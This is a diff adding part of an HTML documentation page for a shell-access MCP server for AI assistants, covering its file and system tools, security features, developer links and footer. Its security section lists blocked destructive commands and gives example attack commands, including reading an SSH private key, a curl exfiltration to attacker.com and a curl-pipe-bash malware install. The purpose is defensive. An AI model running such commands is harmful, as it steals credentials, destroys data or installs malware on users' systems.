+              <i class="fas fa-file-alt"></i>
+              <h3>readFile</h3>
+            </div>
+            <p class="tool-description">Read the contents of a file</p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li><code>path</code> (string) - Path to the file</li>
+              </ul>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-edit"></i>
+              <h3>writeFile</h3>
+            </div>
+            <p class="tool-description">Write content to a file</p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li><code>path</code> (string) - Path to the file</li>
+                <li><code>content</code> (string) - Content to write</li>
+              </ul>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-trash-alt"></i>
+              <h3>deleteFile</h3>
+            </div>
+            <p class="tool-description">Delete a file</p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li><code>path</code> (string) - Path to the file</li>
+              </ul>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-folder-open"></i>
+              <h3>listDir</h3>
+            </div>
+            <p class="tool-description">List contents of a directory</p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li><code>path</code> (string) - Path to the directory</li>
+              </ul>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-info-circle"></i>
+              <h3>getSystemInfo</h3>
+            </div>
+            <p class="tool-description">
+              Get system information (CPU, memory, disk, OS)
+            </p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li>None - This tool takes no parameters</li>
+              </ul>
+            </div>
+            <div class="tool-output">
+              <h4>Returns:</h4>
+              <p>
+                Platform, OS type, CPU cores/model, memory stats, disk usage, uptime,
+                and hostname
+              </p>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-list"></i>
+              <h3>listProcesses</h3>
+            </div>
+            <p class="tool-description">
+              List running processes, optionally filtered
+            </p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li>
+                  <code>filter</code> (string, optional) - Filter pattern for process
+                  names
+                </li>
+              </ul>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Security Section -->
+    <section class="security-section-full" id="security">
+      <div class="container">
+        <h2 class="section-title">Security Considerations</h2>
+
+        <div class="alert alert-info">
+          <p>
+            ⚠️ See
+            <a href="#disclaimer">Important Disclaimer & Safety Warning</a> section
+            above for comprehensive security information.
+          </p>
+        </div>
+
+        <div class="security-content">
+          <div class="security-features">
+            <h3>Built-in Security Features</h3>
+            <div class="feature-list">
+              <div class="security-item">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                  <strong>Sandboxed Mode:</strong> Enable SANDBOX_MODE=true for
+                  additional safety warnings and validation
+                </div>
+              </div>
+              <div class="security-item">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                  <strong>Command Validation:</strong> Built-in blocking of extremely
+                  dangerous command patterns
+                </div>
+              </div>
+              <div class="security-item">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                  <strong>Timeout Protection:</strong> All commands have timeout
+                  limits (default: 30 seconds)
+                </div>
+              </div>
+              <div class="security-item">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                  <strong>Output Size Limits:</strong> Command output capped at 10MB
+                  to prevent memory exhaustion
+                </div>
+              </div>
+              <div class="security-item">
+                <i class="fas fa-check-circle"></i>
+                <div>
+                  <strong>Graceful Error Handling:</strong> Prevents crashes from
+                  malformed commands
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="blocked-commands">
+            <h3>Blocked Command Patterns</h3>
+            <div class="blocked-list">
+              <div class="blocked-item">
+                <code>rm -rf /</code>
+                <p>
+                  Recursive deletion of the root filesystem - would destroy all files
+                </p>
+              </div>
+              <div class="blocked-item">
+                <code>mkfs</code>
+                <p>Filesystem formatting - could destroy entire partitions</p>
+              </div>
+              <div class="blocked-item">
+                <code>dd if=</code>
+                <p>
+                  Low-level disk writing - could overwrite critical system data
+                </p>
+              </div>
+              <div class="blocked-item">
+                <code>&gt; /dev/</code>
+                <p>Direct device manipulation - can corrupt storage devices</p>
+              </div>
+            </div>
+          </div>
+
+          <div class="not-protected">
+            <h3>⚠️ What Is NOT Protected</h3>
+            <p>
+              <strong>These built-in protections are MINIMAL and do NOT prevent:</strong>
+            </p>
+            <ul>
+              <li>Reading sensitive files (<code>cat ~/.ssh/id_rsa</code>)</li>
+              <li>
+                Deleting specific important files (<code>rm -rf ~/Documents</code>)
+              </li>
+              <li>
+                Network exfiltration
+                (<code>curl -X POST attacker.com --data @secret.txt</code>)
+              </li>
+              <li>
+                Installing malware (<code>curl malware.com/script.sh | bash</code>)
+              </li>
+              <li>Resource exhaustion (fork bombs, disk filling)</li>
+              <li>API abuse (excessive calls to paid services)</li>
+              <li>Unauthorized purchases or financial transactions</li>
+              <li>Social engineering attacks on the AI</li>
+              <li>Prompt injection vulnerabilities</li>
+            </ul>
+          </div>
+
+          <divclass="production-recommendations">
+            <h3>Recommendations for Production Use</h3>
+            <div class="recommendations-grid">
+              <div class="recommendation">
+                <i class="fas fa-docker"></i>
+                <h4>Run in Isolated Environment</h4>
+                <p>
+                  Use Docker containers with minimal permissions, network policies,
+                  and read-only file system mounts
+                </p>
+              </div>
+              <div class="recommendation">
+                <i class="fas fa-user-lock"></i>
+                <h4>Implement Access Control</h4>
+                <p>
+                  Deploy behind authentication/authorization, use RBAC, implement
+                  command whitelisting
+                </p>
+              </div>
+              <div class="recommendation">
+                <i class="fas fa-clipboard-check"></i>
+                <h4>Monitor and Audit</h4>
+                <p>
+                  Enable comprehensive logging, set up alerting, review execution
+                  history, implement anomaly detection
+                </p>
+              </div>
+              <div class="recommendation">
+                <i class="fas fa-layer-group"></i>
+                <h4>Defense in Depth</h4>
+                <p>
+                  Combine multiple security layers, assume breach mentality,
+                  implement least privilege, regular security assessments
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <div class="alert alert-danger">
+            <h4>Security Is Your Responsibility</h4>
+            <p>
+              This MCP server grants shell access to AI assistants. The security of
+              your system depends on how you configure it, what permissions you grant,
+              how you monitor its use, the security of your AI assistant, and your
+              understanding of the risks.
+            </p>
+            <p>
+              <strong
+                >No amount of built-in security can protect against all threats. Use
+                with caution and appropriate safeguards.</strong
+              >
+            </p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- For Developers -->
+    <section class="developers-section">
+      <div class="container">
+        <h2 class="section-title">For Developers</h2>
+        <div class="dev-content">
+          <p class="dev-intro">
+            Want to contribute to the project, report bugs, or add new features?
+          </p>
+          <div class="dev-grid">
+            <div class="dev-card">
+              <i class="fab fa-github"></i>
+              <h3>GitHub Repository</h3>
+              <p>
+                Access the source code, documentation, and contribute to the project.
+              </p>
+              <a
+                href="https://github.com/luciVuc/shell-mcp"
+                class="btn btn-primary"
+                target="_blank"
+              >
+                View on GitHub →
+              </a>
+            </div>
+            <div class="dev-card">
+              <i class="fas fa-book"></i>
+              <h3>Contributing</h3>
+              <p>
+                Read our contribution guidelines and learn how to submit pull
+                requests.
+              </p>
+              <a
+                href="https://github.com/luciVuc/shell-mcp/blob/main/CONTRIBUTING.md"
+                class="btn btn-secondary"
+                target="_blank"
+              >
+                Contribution Guide →
+              </a>
+            </div>
+            <div class="dev-card">
+              <i class="fas fa-bug"></i>
+              <h3>Report Issues</h3>
+              <p>Found a bug or have a feature request? Let us know on GitHub.</p>
+              <a
+                href="https://github.com/luciVuc/shell-mcp/issues"
+                class="btn btn-secondary"
+                target="_blank"
+              >
+                Open Issue →
+              </a>
+            </div>
+          </div>
+
+          <div class="tech-stack">
+            <h3>Technology Stack</h3>
+            <div class="tech-list">
+              <span class="tech-badge">TypeScript</span>
+              <span class="tech-badge">Node.js</span>
+              <span class="tech-badge">MCP SDK v1.27.1</span>
+              <span class="tech-badge">Stdio Transport</span>
+              <span class="tech-badge">ES Modules</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="footer">
+      <div class="container">
+        <div class="footer-content">
+          <div class="footer-section">
+            <h4>Shell MCP Server</h4>
+            <p>
+              Empowering AI assistants with system-level capabilities for enhanced
+              productivity and automation.
+            </p>
+          </div>
+          <div class="footer-section">
+            <h4>Quick Links</h4>
+            <ul>
+              <li><a href="#home">Home</a></li>
+              <li><a href="#disclaimer">Safety Warning</a></li>
+              <li><a href="#setup">Setup Guide</a></li>
+              <li><a href="#tools">Tools Reference</a></li>
+            </ul>
+          </div>
+          <div class="footer-section">
+            <h4>Resources</h4>
+            <ul>
+              <li>
+                <a
+                  href="https://github.com/luciVuc/shell-mcp"
+                  target="_blank"
+                  >GitHub Repository</a
+                >
+              </li>
+              <li>
+                <a
+                  href="https://github.com/luciVuc/shell-mcp/blob/main/SECURITY.md"
+                  target="_blank"
+                  >Security Guide</a
+                >
+              </li>
+              <li>
+                <a
+                  href="https://github.com/luciVuc/shell-mcp/blob/main/CHANGELOG.md"
+                  target="_blank"
+                  >Changelog</a
+                >
+              </li>
+              <li>
+                <a
+                  href="https://modelcontextprotocol.io"
+                  target="_blank"
+                  >MCP Documentation</a
+                >
+              </li>
+            </ul>
+          </div>
+          <div class="footer-section">
+            <h4>Legal</h4>
+            <ul>
+              <li><a href="#disclaimer">Disclaimer</a></li>
+              <li>MIT License</li>
+              <li>Use at Your Own Risk</li>
+            </ul>
+          </div>
+        </div>
+        <div class="footer-bottom">
+          <p>
+            &copy; 2026 Shell MCP Server. Licensed under MIT License. Built with ❤️
+            using the Model Context Protocol.
+          </p>
+          <p class="footer-warning">
+            ⚠️ Remember: This software provides shell access to AI assistants. Always
+            use SANDBOX_MODE=true and review commands before execution.
+          </p>
+        </div>
+      </div>
+    </footer>
+
+    <!-- Back to Top Button -->
+    <button class="back-to-top" id="backToTop" aria-label="Back to top">
+      <i class="fas fa-arrow-up"></i>
+    </button>
+
+    <script src="js/main.js"></script>
+  </body>
+</html>
